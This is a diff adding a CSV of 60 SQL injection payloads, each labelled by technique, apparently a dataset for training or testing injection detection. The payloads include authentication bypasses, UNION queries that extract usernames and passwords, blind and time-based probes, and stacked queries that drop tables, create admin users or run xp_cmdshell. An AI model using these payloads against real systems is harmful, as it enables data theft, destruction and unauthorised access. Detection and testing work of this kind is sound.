@@ -1,0 +1,61 @@
+id,text,category
+1,' OR '1'='1' --,auth_bypass
+2,admin' --,auth_bypass
+3,"' OR 1=1 #",auth_bypass
+4,"' OR 'x'='x",auth_bypass
+5,"') OR ('1'='1",auth_bypass
+6,"' OR '1'='1'/*",auth_bypass
+7,"' UNION SELECT NULL--",union
+8,"' UNION SELECT NULL,NULL--",union
+9,"' UNION SELECT username,password FROM users--",union
+10,"' UNION SELECT 1, 'a', 'b'--",union
+11,"' UNION SELECT @@version--",union
+12,"' UNION SELECT database()--",union
+13,"'",error_based
+14,"''",error_based
+15,"1'",error_based
+16,"1' AND 1=1",error_based
+17,"1' AND 1=2",error_based
+18,"1' OR '1'='1",error_based
+19,"1' OR '1'='2",error_based
+20,"1' AND (SELECT 1 FROM (SELECT COUNT(*), CONCAT(version(), FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)",error_based
+21,"1' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT version()), 0x7e))",error_based
+22,"1' AND UPDATEXML(1, CONCAT(0x7e, (SELECT version()), 0x7e), 1)",error_based
+23,"1' AND (SELECT 1 FROM (SELECT SLEEP(5))a)",boolean_blind
+24,"1' AND 1=1 --",boolean_blind
+25,"1' AND 1=2 --",boolean_blind
+26,"1' AND 'a'='a",boolean_blind
+27,"1' AND 'a'='b",boolean_blind
+28,"1' OR 1=1 --",boolean_blind
+29,"1' OR 1=2 --",boolean_blind
+30,"1' AND ASCII(SUBSTRING((SELECT database()),1,1)) > 64 --",boolean_blind
+31,"1' AND LENGTH(database()) > 0 --",boolean_blind
+32,"1'; WAITFOR DELAY '0:0:5' --",time_based
+33,"1' AND SLEEP(5) --",time_based
+34,"1' AND (SELECT 1 FROM (SELECT SLEEP(5))a) --",time_based
+35,"1' OR SLEEP(5) --",time_based
+36,"1'; SELECT pg_sleep(5) --",time_based
+37,"1' AND BENCHMARK(10000000,MD5(1)) --",time_based
+38,"1' AND SLEEP(5)#",time_based
+39,"1' AND SLEEP(5)/*",time_based
+40,"1' AND SLEEP(5);--",time_based
+41,"1' AND DBMS_PIPE.RECEIVE_MESSAGE('a',5) --",time_based
+42,"1'; DROP TABLE users --",stacked
+43,"1'; DROP TABLE users; --",stacked
+44,"1'; INSERT INTO users VALUES ('admin','admin') --",stacked
+45,"1'; UPDATE users SET role='admin' --",stacked
+46,"1'; DELETE FROM users --",stacked
+47,"1'; EXEC xp_cmdshell('dir') --",stacked
+48,"1'; CREATE USER hacker IDENTIFIED BY 'pass' --",stacked
+49,"1'; GRANT ALL ON *.* TO 'hacker' --",stacked
+50,"1'; SHUTDOWN --",stacked
+51,"1'; SELECT * FROM users --",stacked
+52,"' OR 1=1 LIMIT 1 --",auth_bypass
+53,"admin' OR '1'='1'/*",auth_bypass
+54,"' OR 'a'='a",auth_bypass
+55,"admin'--",auth_bypass
+56,"' UNION SELECT user()--",union
+57,"' UNION SELECT 1,2,3,4,5--",union
+58,"1' AND (SELECT 1 FROM (SELECT COUNT(*), CONCAT(version(), FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a) --",error_based
+59,"1' AND SLEEP(10) --",time_based
+60,"1'; EXEC master..xp_cmdshell 'ping 127.0.0.1' --",stacked
